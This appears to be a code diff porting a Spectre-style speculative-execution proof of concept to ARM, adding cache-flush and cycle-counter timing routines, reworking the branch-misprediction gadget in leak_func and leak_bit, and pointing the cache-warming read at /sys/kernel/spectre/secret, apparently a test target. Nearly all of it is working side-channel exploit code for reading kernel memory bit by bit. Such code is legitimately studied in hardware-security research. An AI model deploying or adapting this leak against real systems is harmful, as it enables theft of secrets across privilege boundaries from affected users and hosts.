@@ -9,12 +9,61 @@
 #include <stdbool.h>
 #include <ctype.h>
 
+#ifdef __x86_64__
+#include <x86intrin.h> /* for rdtscp and clflush */
+#endif
+
+#ifdef __x86_64__
+static inline void flush(void *addr) {
+    _mm_clflush(addr);
+}
+#elif defined __arm__
+static inline void flush(void *addr) {
+#define CACHE_LINE_SIZE 32
+    uint32_t s, e;
+    s = ((uintptr_t) addr) & ~(CACHE_LINE_SIZE - 1);
+    e = s + CACHE_LINE_SIZE - 4;
+    __builtin___clear_cache ((void *)s, (void*)e);
+}
+#endif
+
+#ifdef __x86_64__
+static inline uint64_t timed_read(volatile uint8_t *addr) {
+    register uint64_t time1, time2;
+    unsigned int junk = 0;
+
+    time1 = __rdtscp( & junk); /* READ TIMER */
+    junk = * addr; /* MEMORY ACCESS TO TIME */
+    time2 = __rdtscp( & junk) - time1; /* READ TIMER & COMPUTE ELAPSED TIME */
+
+    return time2;
+}
+#elif defined __arm__
+/* Cortex A9 PMU counter */
+static inline uint64_t timed_read(volatile uint8_t *addr) {
+    register uint32_t time;
+    int junk = 0;
+
+    asm volatile ("mcr p15, 0, %0, c9, c13, 0" :: "r"(0));
+    junk = * addr; /* MEMORY ACCESS TO TIME */
+    asm volatile ("mrc p15, 0, %0, c9, c13, 0" : "=r"(time));
+    return (uint64_t) time;
+}
+#endif
+
+
+#if defined __arm__
+/*#define pipeline_flush() asm volatile("isb")*/
+#define pipeline_flush()
+#else
 /* memory clobber is not actually true, but serves as a compiler barrier */
 #define pipeline_flush() asm volatile("mov $0, %%eax\n\tcpuid" : /*out*/ : /*in*/ : "rax","rbx","rcx","rdx","memory")
 #define clflush(addr) asm volatile("clflush (%0)"::"r"(addr):"memory")
 #define read_byte(addr) asm volatile("mov (%0), %%r11"::"r"(addr):"r11","memory")
 #define rdtscp() ({unsigned int result; asm volatile("rdtscp":"=a"(result)::"rdx","rcx","memory"); result;})
+#endif
 
+#if 0
 int timed_load(void *ptr) {
   pipeline_flush();
   unsigned int t1 = rdtscp();
@@ -24,6 +73,7 @@ int timed_load(void *ptr) {
   pipeline_flush();
   return t2 - t1;
 }
+#endif
 
 /* leak_func_condition is in an otherwise unused page to prevent interference */
 unsigned long leak_func_condition_[0x3000];
@@ -32,18 +82,23 @@ unsigned long leak_func_condition_[0x3000];
 /* Most code isn't optimized to make the compiler's output more predictable,
  * but this function should probably be optimized.
  */
-__attribute__((noclone,noinline,optimize(3))) unsigned char leak_func(uint8_t *timing_leak_array, uint8_t *source_ptr, unsigned int bitmask, unsigned int bitshift) {
+
+uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
+#pragma GCC push_options
+#pragma GCC optimize ("O2")
+unsigned char leak_func(uint8_t *timing_leak_array, uint8_t *source_ptr, unsigned int bitmask, unsigned int bitshift) {
   pipeline_flush();
   /* run the branch if the high-latency load returns zero.
    * if the logic was the other way around, Intel's heuristic
    * where high-latency loads speculatively return zero (?)
    * would probably bite.
    */
-  if (__builtin_expect(*leak_func_condition == 0, 1)) {
-    return timing_leak_array[((*source_ptr)&bitmask)<<bitshift];
+  if (*leak_func_condition == 0) {
+    temp  &= timing_leak_array[((*source_ptr)&bitmask)<<bitshift];
   }
-  return 0;
 }
+#pragma GCC pop_options
+
 
 /* "leak" from here when conditioning the branch predictor */
 uint8_t dummy_array[1];
@@ -65,7 +120,7 @@ int leak_bit(unsigned long byte_addr, int bit_idx) {
   uint8_t *secret_arrays[32];
   for (int i=0; i<31; i++) {
     secret_arrays[i] = dummy_array;
-  } 
+  }
   secret_arrays[31] = (void*)byte_addr;
 
   unsigned int votes_0 = 0;
@@ -77,15 +132,15 @@ int leak_bit(unsigned long byte_addr, int bit_idx) {
     char discard;
     pread(freshen_fd, &discard, 1, 0);
     pipeline_flush();
-    clflush(timing_leak_array);
-    clflush(timing_leak_array + (1<<10));
+    flush(timing_leak_array);
+    flush(timing_leak_array + (1<<10));
     *leak_func_condition = (mislead == 31);
     pipeline_flush();
-    clflush(leak_func_condition);
+    flush(leak_func_condition);
     pipeline_flush();
     leak_func(timing_leak_array, cur_secret_array, 1<<bit_idx, 10-bit_idx);
-    uint32_t latency_at_b0 = timed_load(timing_leak_array);
-    uint32_t latency_at_b1 = timed_load(timing_leak_array + (1<<10));
+    uint64_t latency_at_b0 = timed_read(timing_leak_array);
+    uint64_t latency_at_b1 = timed_read(timing_leak_array + (1<<10));
     if (mislead == 31) {
       //printf("(%d,%d)\t", latency_at_b0, latency_at_b1);
       votes_0 += (latency_at_b0 < latency_at_b1);
@@ -156,7 +211,8 @@ int main(int argc, char **argv) {
    * to make the kernel load the core_pattern (and a couple other
    * data structures) into the CPU's data cache
    */
-  freshen_fd = open("/proc/sys/kernel/core_pattern", O_RDONLY);
+  /*freshen_fd = open("/proc/sys/kernel/core_pattern", O_RDONLY);*/
+  freshen_fd = open("/sys/kernel/spectre/secret", O_RDONLY);
   if (freshen_fd == -1)
     err(1, "open corepat");
 
